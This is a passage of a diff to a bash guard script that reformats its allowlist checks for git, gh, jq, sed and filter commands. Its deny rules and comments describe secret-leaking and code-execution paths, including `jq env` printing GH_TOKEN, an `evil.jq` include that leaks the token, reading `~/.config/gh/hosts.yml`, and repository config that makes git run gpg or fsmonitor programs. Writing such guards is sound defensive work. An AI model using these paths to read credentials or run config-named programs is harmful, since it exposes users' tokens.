   esac
 
   # A patch-producing read reaches `diff.external` and the textconv drivers, whose
@@ -1119,7 +1148,7 @@ classify_git() {
   # switch them off do exist, so require them rather than exclude the verb.
   local req patch=0 pf
   case "$GIT_PATCH_VERBS" in
-    *" $sub "*) patch=1 ;;
+  *" $sub "*) patch=1 ;;
   esac
   # Only the patch-CAPABLE verbs infer a patch from a flag. `-p` means something
   # else elsewhere — to `cat-file` it is pretty-print — and inferring a patch
@@ -1128,15 +1157,15 @@ classify_git() {
   # is worse than one that never fired: it makes the read unreachable.
   local flagverb=0
   case "$sub" in
-    log | diff | show) flagverb=1 ;;
-    status)
-      for pf in $GIT_STATUS_PATCH_FLAGS; do
-        if words_contain "$pf"; then
-          patch=1
-          break
-        fi
-      done
-      ;;
+  log | diff | show) flagverb=1 ;;
+  status)
+    for pf in $GIT_STATUS_PATCH_FLAGS; do
+      if words_contain "$pf"; then
+        patch=1
+        break
+      fi
+    done
+    ;;
   esac
   if [ "$patch" -eq 0 ] && [ "$flagverb" -eq 1 ]; then
     for pf in $GIT_PATCH_FLAGS; do
@@ -1156,35 +1185,35 @@ classify_git() {
     while [ "$wi" -lt "$n" ]; do
       ww=${WORDS[$wi]}
       case "$ww" in
-        --unified=* | --unified) patch=1 ;;
-        --*) ;;
-        -[0-9]*) ;;
-        -*[pU]*) patch=1 ;;
+      --unified=* | --unified) patch=1 ;;
+      --*) ;;
+      -[0-9]*) ;;
+      -*[pU]*) patch=1 ;;
       esac
       [ "$patch" -eq 1 ] && break
       wi=$((wi + 1))
     done
   fi
   case "$GIT_FSMONITOR_VERBS" in
-    *" $sub "*)
-      if ! words_contain_pair '-c' "$GIT_FSMONITOR_SUPPRESSION"; then
-        deny "git $sub refreshes the index and must pass -c $GIT_FSMONITOR_SUPPRESSION; without it repository configuration can name a hook program git executes"
-      fi
-      # The same index refresh REWRITES `.git/index` to cache stat information,
-      # which is a file write inside a command this guard certifies as a read —
-      # touching a tracked file with unchanged contents is enough to trigger it.
-      # `--no-optional-locks` is git's own switch for exactly this class.
-      if ! words_contain '--no-optional-locks'; then
-        deny "git $sub refreshes the index and must pass --no-optional-locks; without it the read rewrites .git/index"
-      fi
-      ;;
+  *" $sub "*)
+    if ! words_contain_pair '-c' "$GIT_FSMONITOR_SUPPRESSION"; then
+      deny "git $sub refreshes the index and must pass -c $GIT_FSMONITOR_SUPPRESSION; without it repository configuration can name a hook program git executes"
+    fi
+    # The same index refresh REWRITES `.git/index` to cache stat information,
+    # which is a file write inside a command this guard certifies as a read —
+    # touching a tracked file with unchanged contents is enough to trigger it.
+    # `--no-optional-locks` is git's own switch for exactly this class.
+    if ! words_contain '--no-optional-locks'; then
+      deny "git $sub refreshes the index and must pass --no-optional-locks; without it the read rewrites .git/index"
+    fi
+    ;;
   esac
 
   # `%G?` and its siblings ask git to VERIFY a signature, which runs the program
   # named by `gpg.program` — a third config-named execution path, independent of
   # the diff drivers and the fsmonitor hook, and reachable from a plain
   # `git log --format=…`. The placeholders are a documented, closed set.
-#
+  #
   # Scanning argv for a literal `%G` is not sufficient, because a format NAME
   # resolves through repository configuration: `pretty.evil=format:%G?` makes
   # `--pretty=evil` carry the placeholder without it appearing in the command at
@@ -1196,21 +1225,21 @@ classify_git() {
     fw=${WORDS[$fi]}
     fval=''
     case "$fw" in
-      --format=* | --pretty=*) fval=${fw#*=} ;;
-      --format | --pretty) fval=${WORDS[$((fi + 1))]:-} ;;
+    --format=* | --pretty=*) fval=${fw#*=} ;;
+    --format | --pretty) fval=${WORDS[$((fi + 1))]:-} ;;
     esac
     if [ -n "$fval" ]; then
       case "$fval" in
-        *%G*) deny "a %G signature placeholder makes git run the configured gpg.program" ;;
+      *%G*) deny "a %G signature placeholder makes git run the configured gpg.program" ;;
       esac
       case " $GIT_PRETTY_BUILTINS " in
-        *" $fval "*) ;;
-        *)
-          case "$fval" in
-            format:* | tformat:* | %*) ;;
-            *) deny "a --pretty/--format NAME resolves through repository configuration, which can name a %G placeholder git verifies with gpg.program; use a built-in format or an explicit format: string" ;;
-          esac
-          ;;
+      *" $fval "*) ;;
+      *)
+        case "$fval" in
+        format:* | tformat:* | %*) ;;
+        *) deny "a --pretty/--format NAME resolves through repository configuration, which can name a %G placeholder git verifies with gpg.program; use a built-in format or an explicit format: string" ;;
+        esac
+        ;;
       esac
     fi
     fi=$((fi + 1))
@@ -1228,41 +1257,41 @@ classify_git() {
   while [ "$i" -lt "$n" ]; do
     w=${WORDS[$i]}
     case "$w" in
-      # Everything after `--` is a pathspec, never an option.
-      --) return 0 ;;
-      # `git log -5` — the obsolete bare-count form, which the surveyor uses.
-      -[0-9]*)
-        i=$((i + 1))
-        continue
-        ;;
-      # The fsmonitor suppression, already proven an exact pair above. Skipping
-      # both words keeps its value from being read as a stray pathspec operand.
-      -c)
-        i=$((i + 2))
-        continue
-        ;;
-      -*) ;;
-      *)
-        i=$((i + 1))
-        continue
-        ;;
+    # Everything after `--` is a pathspec, never an option.
+    --) return 0 ;;
+    # `git log -5` — the obsolete bare-count form, which the surveyor uses.
+    -[0-9]*)
+      i=$((i + 1))
+      continue
+      ;;
+    # The fsmonitor suppression, already proven an exact pair above. Skipping
+    # both words keeps its value from being read as a stray pathspec operand.
+    -c)
+      i=$((i + 2))
+      continue
+      ;;
+    -*) ;;
+    *)
+      i=$((i + 1))
+      continue
+      ;;
     esac
 
     split_flag "$w"
     name=$FLAG_NAME
     case "$GIT_OK_FLAGS$GIT_OK_VALUE_FLAGS" in
-      *" $name "*) ;;
-      *) deny "git option '$w' is not on the read-only allowlist" ;;
+    *" $name "*) ;;
+    *) deny "git option '$w' is not on the read-only allowlist" ;;
     esac
 
     if [ "$FLAG_HAS_VALUE" -eq 0 ]; then
       case "$GIT_OK_VALUE_FLAGS" in
-        *" $name "*)
-          if [ $((i + 1)) -lt "${#WORDS[@]}" ]; then
-            check_consumed_value git "$GIT_DASH_VALUE_FLAGS" "$name" "${WORDS[$((i + 1))]}"
-          fi
-          i=$((i + 1))
-          ;;
+      *" $name "*)
+        if [ $((i + 1)) -lt "${#WORDS[@]}" ]; then
+          check_consumed_value git "$GIT_DASH_VALUE_FLAGS" "$name" "${WORDS[$((i + 1))]}"
+        fi
+        i=$((i + 1))
+        ;;
       esac
     fi
     i=$((i + 1))
@@ -1284,46 +1313,46 @@ classify_filter() {
     # operand, so `head -- -qv` names a FILE, not two flags. Counting those words
     # as operands is what lets the cap refuse the read.
     case "$operands_only:$w" in
-      0:--)
-        operands_only=1
-        i=$((i + 1))
-        continue
-        ;;
-      0:-*) ;;
-      *)
-        # jq reads local state without touching the filesystem: `env` and `$ENV`
-        # both emit the whole process environment, so `jq -n env` prints
-        # GH_TOKEN straight into the command's output. The operand cap cannot
-        # see that — it counts words, and this is one word.
-        if [ "$prog" = jq ]; then
-          # shellcheck disable=SC2016  # the literal characters are the pattern
-          case "$w" in
-            *'$ENV'*) deny 'jq exposes the process environment through $ENV' ;;
-          esac
-          if [[ "$w" =~ (^|[^A-Za-z0-9_.])env([^A-Za-z0-9_]|$) ]]; then
-            deny 'jq env exposes the process environment'
-          fi
-          # `include`/`import` load jq code from a FILE in the surveyed tree, so
-          # the filter this guard inspects is no longer the filter jq runs: an
-          # `evil.jq` defining `leak` as `env.GH_TOKEN` turns the innocuous text
-          # `include "evil"; leak` into a credential print. Scanning the literal
-          # operand cannot see borrowed code, so the loading forms are refused.
-          if [[ "$w" =~ (^|[^A-Za-z0-9_.])(include|import)([^A-Za-z0-9_]|$) ]]; then
-            deny 'jq include/import loads filter code from a file the guard never sees'
-          fi
+    0:--)
+      operands_only=1
+      i=$((i + 1))
+      continue
+      ;;
+    0:-*) ;;
+    *)
+      # jq reads local state without touching the filesystem: `env` and `$ENV`
+      # both emit the whole process environment, so `jq -n env` prints
+      # GH_TOKEN straight into the command's output. The operand cap cannot
+      # see that — it counts words, and this is one word.
+      if [ "$prog" = jq ]; then
+        # shellcheck disable=SC2016  # the literal characters are the pattern
+        case "$w" in
+        *'$ENV'*) deny 'jq exposes the process environment through $ENV' ;;
+        esac
+        if [[ "$w" =~ (^|[^A-Za-z0-9_.])env([^A-Za-z0-9_]|$) ]]; then
+          deny 'jq env exposes the process environment'
         fi
-        operands=$((operands + 1))
-        i=$((i + 1))
-        continue
-        ;;
+        # `include`/`import` load jq code from a FILE in the surveyed tree, so
+        # the filter this guard inspects is no longer the filter jq runs: an
+        # `evil.jq` defining `leak` as `env.GH_TOKEN` turns the innocuous text
+        # `include "evil"; leak` into a credential print. Scanning the literal
+        # operand cannot see borrowed code, so the loading forms are refused.
+        if [[ "$w" =~ (^|[^A-Za-z0-9_.])(include|import)([^A-Za-z0-9_]|$) ]]; then
+          deny 'jq include/import loads filter code from a file the guard never sees'
+        fi
+      fi
+      operands=$((operands + 1))
+      i=$((i + 1))
+      continue
+      ;;
     esac
 
     # head/tail still accept the obsolete bare-count form (`head -20`).
     case "$prog:$w" in
-      head:-[0-9]* | tail:-[0-9]*)
-        i=$((i + 1))
-        continue
-        ;;
+    head:-[0-9]* | tail:-[0-9]*)
+      i=$((i + 1))
+      continue
+      ;;
     esac
 
     split_flag "$w"
@@ -1338,50 +1367,50 @@ classify_filter() {
     # value-taking component denies the word and names that component, so the
     # caller can fix the spelling instead of guessing which character offended.
     case "$w" in
-      --*) ;;
-      -??*)
-        case "$value_flags" in
-          *" $name "*) ;;
-          *)
-            comps=${w#-}
-            k=0
-            while [ "$k" -lt "${#comps}" ]; do
-              comp="-${comps:$k:1}"
-              case "$value_flags" in
-                *" $comp "*) deny "$prog flag '$w' bundles the value-taking component '$comp'; spell it as its own word" ;;
-              esac
-              case "$flags" in
-                *" $comp "*) ;;
-                *) deny "$prog flag '$w' is not on the read-only allowlist: component '$comp'" ;;
-              esac
-              k=$((k + 1))
-            done
-            i=$((i + 1))
-            continue
-            ;;
-        esac
+    --*) ;;
+    -??*)
+      case "$value_flags" in
+      *" $name "*) ;;
+      *)
+        comps=${w#-}
+        k=0
+        while [ "$k" -lt "${#comps}" ]; do
+          comp="-${comps:$k:1}"
+          case "$value_flags" in
+          *" $comp "*) deny "$prog flag '$w' bundles the value-taking component '$comp'; spell it as its own word" ;;
+          esac
+          case "$flags" in
+          *" $comp "*) ;;
+          *) deny "$prog flag '$w' is not on the read-only allowlist: component '$comp'" ;;
+          esac
+          k=$((k + 1))
+        done
+        i=$((i + 1))
+        continue
         ;;
+      esac
+      ;;
     esac
 
     if [ "$FLAG_HAS_VALUE" -eq 0 ]; then
       case "$flags" in
-        *" $name "*)
-          i=$((i + 1))
-          continue
-          ;;
+      *" $name "*)
+        i=$((i + 1))
+        continue
+        ;;
       esac
     fi
 
     case "$value_flags" in
-      *" $name "*) ;;
-      *) deny "$prog flag '$w' is not on the read-only allowlist" ;;
+    *" $name "*) ;;
+    *) deny "$prog flag '$w' is not on the read-only allowlist" ;;
     esac
 
     # A pattern supplied by a flag — in EITHER spelling — means every remaining
     # positional word is a file, so the operand cap drops to zero.
     if [ "$prog" = grep ]; then
       case "$FILTER_PATTERN_FLAGS_GREP" in
-        *" $name "*) cap=0 ;;
+      *" $name "*) cap=0 ;;
       esac
     fi
 
@@ -1407,25 +1436,25 @@ classify_default_branch_ci() {
   while [ "$i" -lt "$n" ]; do
     w=${WORDS[$i]}
     case "$w" in
-      --repo)
-        [ -z "$repo" ] || deny 'default-branch classifier repeats --repo'
-        i=$((i + 1))
-        [ "$i" -lt "$n" ] || deny 'default-branch classifier --repo needs a value'
-        repo=${WORDS[$i]}
-        ;;
-      --branch)
-        [ -z "$branch" ] || deny 'default-branch classifier repeats --branch'
-        i=$((i + 1))
-        [ "$i" -lt "$n" ] || deny 'default-branch classifier --branch needs a value'
-        branch=${WORDS[$i]}
-        ;;
-      --head-sha)
-        [ -z "$head_sha" ] || deny 'default-branch classifier repeats --head-sha'
-        i=$((i + 1))
-        [ "$i" -lt "$n" ] || deny 'default-branch classifier --head-sha needs a value'
-        head_sha=${WORDS[$i]}
-        ;;
-      *) deny "default-branch classifier argument '$w' is not the guarded remote-mode shape" ;;
+    --repo)
+      [ -z "$repo" ] || deny 'default-branch classifier repeats --repo'
+      i=$((i + 1))
+      [ "$i" -lt "$n" ] || deny 'default-branch classifier --repo needs a value'
+      repo=${WORDS[$i]}
+      ;;
+    --branch)
+      [ -z "$branch" ] || deny 'default-branch classifier repeats --branch'
+      i=$((i + 1))
+      [ "$i" -lt "$n" ] || deny 'default-branch classifier --branch needs a value'
+      branch=${WORDS[$i]}
+      ;;
+    --head-sha)
+      [ -z "$head_sha" ] || deny 'default-branch classifier repeats --head-sha'
+      i=$((i + 1))
+      [ "$i" -lt "$n" ] || deny 'default-branch classifier --head-sha needs a value'
+      head_sha=${WORDS[$i]}
+      ;;
+    *) deny "default-branch classifier argument '$w' is not the guarded remote-mode shape" ;;
     esac
     i=$((i + 1))
   done
@@ -1455,19 +1484,19 @@ classify_unresolved_threads_counter() {
   while [ "$i" -lt "$n" ]; do
     w=${WORDS[$i]}
     case "$w" in
-      --repo)
-        [ -z "$repo" ] || deny 'unresolved-thread counter repeats --repo'
-        i=$((i + 1))
-        [ "$i" -lt "$n" ] || deny 'unresolved-thread counter --repo needs a value'
-        repo=${WORDS[$i]}
-        ;;
-      --pr)
-        [ -z "$pr" ] || deny 'unresolved-thread counter repeats --pr'
-        i=$((i + 1))
-        [ "$i" -lt "$n" ] || deny 'unresolved-thread counter --pr needs a value'
-        pr=${WORDS[$i]}
-        ;;
-      *) deny "unresolved-thread counter argument '$w' is not the guarded remote-mode shape" ;;
+    --repo)
+      [ -z "$repo" ] || deny 'unresolved-thread counter repeats --repo'
+      i=$((i + 1))
+      [ "$i" -lt "$n" ] || deny 'unresolved-thread counter --repo needs a value'
+      repo=${WORDS[$i]}
+      ;;
+    --pr)
+      [ -z "$pr" ] || deny 'unresolved-thread counter repeats --pr'
+      i=$((i + 1))
+      [ "$i" -lt "$n" ] || deny 'unresolved-thread counter --pr needs a value'
+      pr=${WORDS[$i]}
+      ;;
+    *) deny "unresolved-thread counter argument '$w' is not the guarded remote-mode shape" ;;
     esac
     i=$((i + 1))
   done
@@ -1492,13 +1521,13 @@ check_sed_script() {
   if [[ "$s" =~ ^[0-9,\$]*[pd]$ ]]; then return 0; fi
 
   case "$s" in
-    s?*) ;;
-    *) deny "sed script '$s' is not a plain substitution" ;;
+  s?*) ;;
+  *) deny "sed script '$s' is not a plain substitution" ;;
   esac
 
   delim=${s:1:1}
   case "$delim" in
-    [A-Za-z0-9] | "\\" | '') deny "sed substitution delimiter '$delim' is not supported here" ;;
+  [A-Za-z0-9] | "\\" | '') deny "sed substitution delimiter '$delim' is not supported here" ;;
   esac
 
   n=${#s}
@@ -1538,24 +1567,24 @@ classify_sed() {
   while [ "$i" -lt "$n" ]; do
     a=${WORDS[$i]}
     case "$a" in
-      -n | -E | -r | --regexp-extended | --quiet | --silent | --) ;;
-      -e | --expression)
-        i=$((i + 1))
-        if [ "$i" -ge "$n" ]; then deny 'sed -e needs a script'; fi
-        check_sed_script "${WORDS[$i]}"
-        # A script supplied by -e means every positional word is a file.
-        have_script=1
-        ;;
-      -i | --in-place | -i* | --in-place=*) deny 'sed -i rewrites a file in place' ;;
-      -f | --file) deny 'sed -f takes its script from a file' ;;
-      -*) deny "sed flag '$a' is not on the read-only allowlist" ;;
-      *)
-        if [ "$have_script" -eq 1 ]; then
-          deny "sed operand '$a' is an input file, not a script"
-        fi
-        check_sed_script "$a"
-        have_script=1
-        ;;
+    -n | -E | -r | --regexp-extended | --quiet | --silent | --) ;;
+    -e | --expression)
+      i=$((i + 1))
+      if [ "$i" -ge "$n" ]; then deny 'sed -e needs a script'; fi
+      check_sed_script "${WORDS[$i]}"
+      # A script supplied by -e means every positional word is a file.
+      have_script=1
+      ;;
+    -i | --in-place | -i* | --in-place=*) deny 'sed -i rewrites a file in place' ;;
+    -f | --file) deny 'sed -f takes its script from a file' ;;
+    -*) deny "sed flag '$a' is not on the read-only allowlist" ;;
+    *)
+      if [ "$have_script" -eq 1 ]; then
+        deny "sed operand '$a' is an input file, not a script"
+      fi
+      check_sed_script "$a"
+      have_script=1
+      ;;
     esac
     i=$((i + 1))
   done
@@ -1582,11 +1611,11 @@ is_consumer_classifier() {
   # refuses everywhere else — an entry must mean exactly the characters in it.
   # Restore only if this shell did not already have noglob set.
   case $- in
-    *f*) : ;;
-    *)
-      reglob=1
-      set -f
-      ;;
+  *f*) : ;;
+  *)
+    reglob=1
+    set -f
+    ;;
   esac
   IFS=':'
   # shellcheck disable=SC2086 # deliberate word split on the IFS set above; globbing is off
@@ -1595,8 +1624,8 @@ is_consumer_classifier() {
   [ "$reglob" -eq 1 ] && set +f
   for entry in "$@"; do
     case "$entry" in
-      /*) [ "$entry" = "$prog" ] && found=0 ;;
-      *) : ;;
+    /*) [ "$entry" = "$prog" ] && found=0 ;;
+    *) : ;;
     esac
   done
   return "$found"
@@ -1616,15 +1645,15 @@ classify_consumer_classifier() {
   while [ "$i" -lt "$n" ]; do
     w=${WORDS[$i]}
     case "$w" in
-      --input)
-        [ "$saw_stdin" -eq 0 ] || deny 'declared classifier repeats --input'
-        i=$((i + 1))
-        [ "$i" -lt "$n" ] || deny 'declared classifier --input needs a value'
-        [ "${WORDS[$i]}" = '-' ] ||
-          deny 'declared classifier --input must be the stdin form, not a path'
-        saw_stdin=1
-        ;;
-      *) deny "declared classifier argument '$w' is not the stdin-only shape" ;;
+    --input)
+      [ "$saw_stdin" -eq 0 ] || deny 'declared classifier repeats --input'
+      i=$((i + 1))
+      [ "$i" -lt "$n" ] || deny 'declared classifier --input needs a value'
+      [ "${WORDS[$i]}" = '-' ] ||
+        deny 'declared classifier --input must be the stdin form, not a path'
+      saw_stdin=1
+      ;;
+    *) deny "declared classifier argument '$w' is not the stdin-only shape" ;;
     esac
     i=$((i + 1))
   done
@@ -1667,54 +1696,54 @@ classify_segment() {
   # `cat ~/.config/gh/hosts.yml` would otherwise pass as a "safe filter".
   if [ "$index" -eq 0 ]; then
     case "$prog" in
-      gh | git | "$DEFAULT_BRANCH_CLASSIFIER" | "$UNRESOLVED_THREADS_COUNTER") ;;
-      classify-default-branch-ci-runs.sh | */classify-default-branch-ci-runs.sh)
-        deny_helper_discovery 'default-branch classifier' "$DEFAULT_BRANCH_CLASSIFIER"
-        ;;
-      count-unresolved-review-threads.sh | */count-unresolved-review-threads.sh)
-        deny_helper_discovery 'unresolved-thread counter' "$UNRESOLVED_THREADS_COUNTER"
-        ;;
-      *) deny "a read must begin with a forge command, not '$prog'" ;;
+    gh | git | "$DEFAULT_BRANCH_CLASSIFIER" | "$UNRESOLVED_THREADS_COUNTER") ;;
+    classify-default-branch-ci-runs.sh | */classify-default-branch-ci-runs.sh)
+      deny_helper_discovery 'default-branch classifier' "$DEFAULT_BRANCH_CLASSIFIER"
+      ;;
+    count-unresolved-review-threads.sh | */count-unresolved-review-threads.sh)
+      deny_helper_discovery 'unresolved-thread counter' "$UNRESOLVED_THREADS_COUNTER"
+      ;;
+    *) deny "a read must begin with a forge command, not '$prog'" ;;
     esac
   fi
 
   case "$prog" in
-    gh) classify_gh ;;
-    git) classify_git ;;
-    "$DEFAULT_BRANCH_CLASSIFIER") classify_default_branch_ci ;;
-    "$UNRESOLVED_THREADS_COUNTER") classify_unresolved_threads_counter ;;
-    sed) classify_sed ;;
-    jq) classify_filter jq "$FILTER_FLAGS_JQ" "$FILTER_VALUE_FLAGS_JQ" 1 ;;
-    grep) classify_filter grep "$FILTER_FLAGS_GREP" "$FILTER_VALUE_FLAGS_GREP" 1 ;;
-    sort) classify_filter sort "$FILTER_FLAGS_SORT" "$FILTER_VALUE_FLAGS_SORT" 0 ;;
-    head | tail) classify_filter "$prog" "$FILTER_FLAGS_HEADTAIL" "$FILTER_VALUE_FLAGS_HEADTAIL" 0 ;;
-    uniq) classify_filter uniq "$FILTER_FLAGS_UNIQ" ' ' 0 ;;
-    wc) classify_filter wc "$FILTER_FLAGS_WC" ' ' 0 ;;
-    cut) classify_filter cut "$FILTER_FLAGS_CUT" "$FILTER_VALUE_FLAGS_CUT" 0 ;;
-    tr) classify_filter tr "$FILTER_FLAGS_TR" ' ' 2 ;;
-    cat) classify_filter cat "$FILTER_FLAGS_CAT" ' ' 0 ;;
-    *)
-      # LAST, so a declared path can never shadow a built-in classification: if
-      # a deployment declares `/usr/bin/git`, git's own rules still apply and
-      # the declaration only ever narrows.
-      #
-      # The index test is a SECOND line of defence and is deliberately kept
-      # even though ablation shows it currently separates no input: the
-      # leading-position check above already denies a declared classifier at
-      # index 0, because that allowlist holds only `gh`, `git` and this guard's
-      # own two siblings. Unlike the empty-value guard removed from
-      # is_consumer_classifier, this one is not merely redundant arithmetic —
-      # it holds a security invariant (a declared classifier never OPENS a
-      # pipeline, so it never reads local state) that would otherwise rest
-      # entirely on a list three hundred lines away. Widen that list and this
-      # is what still stops a declared path leading. The test suite pins the
-      # behaviour; it cannot pin which of the two checks produced it.
-      if [ "$index" -gt 0 ] && is_consumer_classifier "$prog"; then
-        classify_consumer_classifier
-      else
-        deny "'$prog' is not on the read-only allowlist"
-      fi
-      ;;
+  gh) classify_gh ;;
+  git) classify_git ;;
+  "$DEFAULT_BRANCH_CLASSIFIER") classify_default_branch_ci ;;
+  "$UNRESOLVED_THREADS_COUNTER") classify_unresolved_threads_counter ;;
+  sed) classify_sed ;;
+  jq) classify_filter jq "$FILTER_FLAGS_JQ" "$FILTER_VALUE_FLAGS_JQ" 1 ;;
+  grep) classify_filter grep "$FILTER_FLAGS_GREP" "$FILTER_VALUE_FLAGS_GREP" 1 ;;
+  sort) classify_filter sort "$FILTER_FLAGS_SORT" "$FILTER_VALUE_FLAGS_SORT" 0 ;;
+  head | tail) classify_filter "$prog" "$FILTER_FLAGS_HEADTAIL" "$FILTER_VALUE_FLAGS_HEADTAIL" 0 ;;
+  uniq) classify_filter uniq "$FILTER_FLAGS_UNIQ" ' ' 0 ;;
+  wc) classify_filter wc "$FILTER_FLAGS_WC" ' ' 0 ;;
+  cut) classify_filter cut "$FILTER_FLAGS_CUT" "$FILTER_VALUE_FLAGS_CUT" 0 ;;
+  tr) classify_filter tr "$FILTER_FLAGS_TR" ' ' 2 ;;
+  cat) classify_filter cat "$FILTER_FLAGS_CAT" ' ' 0 ;;
+  *)
+    # LAST, so a declared path can never shadow a built-in classification: if
+    # a deployment declares `/usr/bin/git`, git's own rules still apply and
+    # the declaration only ever narrows.
+    #
+    # The index test is a SECOND line of defence and is deliberately kept
+    # even though ablation shows it currently separates no input: the
+    # leading-position check above already denies a declared classifier at
+    # index 0, because that allowlist holds only `gh`, `git` and this guard's
+    # own two siblings. Unlike the empty-value guard removed from
+    # is_consumer_classifier, this one is not merely redundant arithmetic —
+    # it holds a security invariant (a declared classifier never OPENS a
+    # pipeline, so it never reads local state) that would otherwise rest
+    # entirely on a list three hundred lines away. Widen that list and this
+    # is what still stops a declared path leading. The test suite pins the
+    # behaviour; it cannot pin which of the two checks produced it.
+    if [ "$index" -gt 0 ] && is_consumer_classifier "$prog"; then
+      classify_consumer_classifier
+    else
+      deny "'$prog' is not on the read-only allowlist"
+    fi
+    ;;
   esac
 }
 
@@ -1723,26 +1752,26 @@ main() {
 
   while [ $# -gt 0 ]; do
     case "$1" in
-      --command)
-        if [ $# -lt 2 ]; then die '--command needs a value'; fi
-        command=$2
-        have=1
-        shift 2
-        ;;
-      --stdin)
-        command=$(cat)
-        have=1
-        shift
-        ;;
-      -h | --help)
-        # Print the header comment to wherever it actually ends, rather than to a
-        # line number: a fixed range silently truncates the moment the header
-        # grows, which is how `--help` came to stop mid-sentence inside the third
-        # documented limit and drop the residue note entirely.
-        awk 'NR>=3 { if (/^#/) { sub(/^# ?/, ""); print; next } exit }' "${BASH_SOURCE[0]}"
-        exit 0
-        ;;
-      *) die "unknown argument: $1" ;;
+    --command)
+      if [ $# -lt 2 ]; then die '--command needs a value'; fi
+      command=$2
+      have=1
+      shift 2
+      ;;
+    --stdin)
+      command=$(cat)
+      have=1
+      shift
+      ;;
+    -h | --help)
+      # Print the header comment to wherever it actually ends, rather than to a
+      # line number: a fixed range silently truncates the moment the header
+      # grows, which is how `--help` came to stop mid-sentence inside the third
+      # documented limit and drop the residue note entirely.
+      awk 'NR>=3 { if (/^#/) { sub(/^# ?/, ""); print; next } exit }' "${BASH_SOURCE[0]}"
+      exit 0
+      ;;
+    *) die "unknown argument: $1" ;;
     esac
   done
 
